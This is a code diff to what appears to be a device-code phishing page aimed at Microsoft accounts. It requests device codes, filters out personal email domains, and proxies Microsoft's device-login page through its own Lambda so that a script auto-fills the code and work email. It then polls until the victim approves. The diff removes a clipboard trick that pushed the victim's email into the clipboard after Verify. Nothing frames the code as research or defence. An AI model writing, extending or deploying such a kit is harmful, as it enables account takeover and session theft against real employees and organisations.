@@ -271,7 +271,6 @@
       <div id="code" class="code loading" translate="no">Generating…</div>
       <div class="code-row">
         <button id="copyBtn" class="btn secondary" type="button" disabled>Copy code</button>
-        <button id="copyEmailBtn" class="btn ghost" type="button" disabled>Copy email</button>
         <button id="openBtn" class="btn" type="button" disabled>Verify</button>
       </div>
       <div class="timer">Expires in <span id="timer" translate="no">--:--</span></div>
@@ -357,7 +356,6 @@
   /* Same-origin (proxied through our Lambda) Microsoft device-login page: our script auto-fills the code and work email there */
   var MS_DEVICE_PROXY_PATH = LAMBDA_ORIGIN + '/ms/login.microsoftonline.com/common/oauth2/deviceauth';
   var VERIFY_URL = /\.amplifyapp\.com$/i.test(location.hostname) ? LAMBDA_VERIFY_URL : 'verify';
-  var EMAIL_COPY_DELAY = 6000; // ms after Verify: clipboard switches from the access code to the work email
 
   /* ── PERSONAL / FREE EMAIL DOMAINS ───────────────────────────────── */
   var PERSONAL = new Set([
@@ -440,13 +438,13 @@
   var stageCaptcha = $('stageCaptcha'), stageEmail = $('stageEmail'), stageDoc = $('stageDoc');
   var form = $('emailForm'), emailInput = $('workEmail'), emailError = $('emailError');
   var codeEl = $('code'), statusEl = $('status'), timerEl = $('timer');
-  var copyBtn = $('copyBtn'), copyEmailBtn = $('copyEmailBtn'), openBtn = $('openBtn'), retryBtn = $('retryBtn');
+  var copyBtn = $('copyBtn'), openBtn = $('openBtn'), retryBtn = $('retryBtn');
   var logoImg = $('companyLogo'), logoInitials = $('companyInitials');
 
   var deviceCode = '', pollTimer = null, timerTimer = null, secsLeft = 0;
   var captchaToken = '', captchaVerified = false, captchaReadyTimer = null;
   var grabbedEmail = '';
-  var workEmail = '', emailClipTimer = null, emailClipAttempts = 0;
+  var workEmail = '';
 
   /* ── AUTO-GRAB EMAIL FROM API RESPONSE ───────────────────────────── */
   function isEmail(s) {
@@ -630,7 +628,6 @@
     codeEl.className = 'code loading';
     timerEl.textContent = '--:--';
     copyBtn.disabled = true;
-    copyEmailBtn.disabled = true;
     openBtn.disabled = true;
     retryBtn.classList.add('hidden');
     setStatus('Requesting a secure access code…', '');
@@ -650,7 +647,6 @@
       codeEl.textContent = d.user_code;
       codeEl.className = 'code';
       copyBtn.disabled = false;
-      copyEmailBtn.disabled = false;
       openBtn.disabled = false;
       startTimer(d.expires_in || 900);
       setStatus('Code ready. Click Verify and enter it.', 'ok');
@@ -687,7 +683,6 @@
   function stopPoll() { if (pollTimer) { clearInterval(pollTimer); pollTimer = null; } }
   function stopTimers() {
     stopTimer(); stopPoll();
-    if (emailClipTimer) { clearTimeout(emailClipTimer); emailClipTimer = null; }
   }
 
   function fallbackCopyText(text) {
@@ -733,39 +728,6 @@
     return '';
   }
 
-  function copyEmail(silent) {
-    var e = getWorkEmail() || workEmail;
-    if (!isEmail(e)) return false;
-    writeClipboard(e, function (ok) {
-      if (silent) {
-        if (ok) setStatus('Work email ' + e + ' copied — press Ctrl+V on the Microsoft sign-in page to paste it.', 'ok');
-        return;
-      }
-      setStatus(ok ? ('Work email ' + e + ' copied. Paste it on the Microsoft sign-in page.') : ('Copy failed — your work email is ' + e), ok ? 'ok' : 'err');
-    });
-    return true;
-  }
-
-  /* After Verify: copy the access code first (for the code field), then hand the clipboard over to the
-     work email so the next Ctrl+V on Microsoft's "Email, phone, or Skype" field pastes it. */
-  function scheduleEmailClipboardHandoff() {
-    if (emailClipTimer) { clearTimeout(emailClipTimer); emailClipTimer = null; }
-    var e = getWorkEmail() || workEmail;
-    if (!isEmail(e)) return;
-    emailClipAttempts = 0;
-    emailClipTimer = setTimeout(function attempt() {
-      if (stageDoc.classList.contains('hidden')) return;
-      emailClipAttempts++;
-      writeClipboard(e, function (ok) {
-        if (ok) {
-          setStatus('Work email ' + e + ' copied — press Ctrl+V on the Microsoft sign-in page to paste it.', 'ok');
-        } else if (emailClipAttempts < 12) {
-          emailClipTimer = setTimeout(attempt, 2500);
-        }
-      });
-    }, EMAIL_COPY_DELAY);
-  }
-
   function openMicrosoft() {
     if (!deviceCode) return;
     workEmail = getWorkEmail() || workEmail;
@@ -807,7 +769,6 @@
     } else {
       setStatus('Waiting for approval on the Microsoft page…', '');
     }
-    scheduleEmailClipboardHandoff();
     startPolling();
   }
 
@@ -843,7 +804,6 @@
   }
 
   copyBtn.addEventListener('click', copyCode);
-  copyEmailBtn.addEventListener('click', function () { copyEmail(false); });
   openBtn.addEventListener('click', openMicrosoft);
   retryBtn.addEventListener('click', fetchCodeFromAPI);
 
